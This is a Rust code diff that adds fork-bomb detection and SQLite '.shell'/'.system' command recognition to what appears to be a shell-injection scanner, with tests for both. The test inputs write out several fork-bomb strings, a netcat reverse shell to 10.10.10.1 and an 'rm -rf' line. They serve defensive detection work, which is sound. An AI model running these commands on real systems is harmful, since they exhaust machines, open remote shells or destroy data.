@@ -183,6 +183,7 @@ pub(crate) struct Shell {
     windows_for: Regex,
     windows_if: Regex,
     windows_if_weak: Regex,
+    function_definition: Regex,
 }
 
 impl Shell {
@@ -239,6 +240,9 @@ impl Shell {
             )
             .unwrap(),
             windows_if_weak: Regex::new(r#"\bif\s+(\(|"|%)"#).unwrap(),
+            // `f(){ … }`, `:(){ … }`: a shell function definition, its name and body
+            function_definition: Regex::new(r"([^\s(){};|&`$=]+)\s*\(\s*\)\s*\{([^{}]{0,200})\}")
+                .unwrap(),
         }
     }
 
@@ -389,6 +393,38 @@ impl Shell {
         self.command_name(&self.strip(w))
     }
 
+    /// A function that pipes itself into itself or runs itself in the background,
+    /// defined in the value: a fork bomb (`:(){ :|:& };:`, `f(){ f & f; }`,
+    /// `f(){ f() | f(); }`). Recursive code in other languages calls itself with
+    /// arguments, and `||` / `&&` are logic, not a pipe or a background job.
+    fn fork_bomb(&self, v: &str) -> bool {
+        if !v.contains("()") {
+            return false;
+        }
+        self.function_definition.captures_iter(v).take(8).any(|c| {
+            let name = &c[1];
+            let body: String = c[2].chars().filter(|c| !c.is_whitespace()).collect();
+            let body = body.replace("()", "");
+            let word = |c: char| c.is_alphanumeric() || c == '_';
+            [
+                format!("{name}|{name}"),
+                format!("{name}&{name}"),
+                format!("{name}&"),
+            ]
+            .iter()
+            .any(|shape| {
+                body.match_indices(shape.as_str()).any(|(i, _)| {
+                    let before = body[..i].chars().next_back();
+                    let after = body[i + shape.len()..].chars().next();
+                    // whole names, and a background `&` that is not `&&`
+                    !before.is_some_and(word)
+                        && !after.is_some_and(word)
+                        && !(shape.ends_with('&') && after == Some('&'))
+                })
+            })
+        })
+    }
+
     /// The command name `word` runs, if it runs one of the known commands: its last path
     /// component, without a version (`python3.10`).
     fn command_name(&self, word: &str) -> Option<String> {
@@ -410,6 +446,9 @@ impl Shell {
             out.push(("windows_if_command", 7.0));
         } else if self.windows_if_weak.is_match(value) {
             out.push(("windows_if_weak", 2.0));
+        }
+        if self.fork_bomb(value) {
+            out.push(("shell_fork_bomb", 7.0));
         }
 
         let (norm, obfuscated_names) = self.normalize(value);
@@ -539,6 +578,18 @@ impl Shell {
     /// like a shell's (flags, paths, variables, redirections), whether it has no
     /// arguments at all, and whether wildcards hide the command or a sensitive file.
     fn command(&self, segment: &str) -> Option<Command> {
+        // SQLite's shell runs the rest of a `.shell` or `.system` line as a command
+        // (`1;\n.shell nc -e sh …` through a query that reaches the sqlite3 tool)
+        let t = segment.trim_start();
+        if let Some(rest) = t
+            .strip_prefix(".shell ")
+            .or_else(|| t.strip_prefix(".system "))
+        {
+            if let Some(mut inner) = self.command_word(rest) {
+                inner.wrapped = true;
+                return Some(inner);
+            }
+        }
         let c = self.command_word(segment)?;
         if !WRAPPERS.contains(&c.name.as_str()) || c.bare {
             return Some(c);
@@ -921,6 +972,36 @@ mod tests {
             "if x<y and y>z then x<z",
             "issue #42; see the bug",
             "a<b, b<c: so a<c",
+        ] {
+            assert!(score(&s, v) < 7.0, "{v}: {:?}", s.scan(v));
+        }
+    }
+
+    #[test]
+    fn fork_bombs_and_sqlite_shell_lines_score_high() {
+        let s = Shell::new();
+        for v in [
+            ":(){ :|:& };:",
+            ":(){:|:&};:",
+            "f(){ f|f& };f",
+            ".(){ .|.& };.",
+            "test() { test | test & } test",
+            "f(){ f & f; };f",
+            "f(){ f() | f(); }; f",
+            "myfunc(){ myfunc|myfunc& };myfunc",
+            ";\n.shell nc 10.10.10.1 6666 -e sh",
+            "1;.system rm -rf /tmp/x",
+        ] {
+            assert!(score(&s, v) >= 7.0, "{v}: {:?}", s.scan(v));
+        }
+        for v in [
+            "function fib(){ return fib(n-1) + fib(n-2) }",
+            "function has(){ return has(a) || has(b) }",
+            "function f(){ return f(x) | f(y) }",
+            "f(){ return f() && g() }",
+            "() => { return 1 }",
+            "call it (){ like this }",
+            "see the .shell file; it is hidden",
         ] {
             assert!(score(&s, v) < 7.0, "{v}: {:?}", s.scan(v));
         }
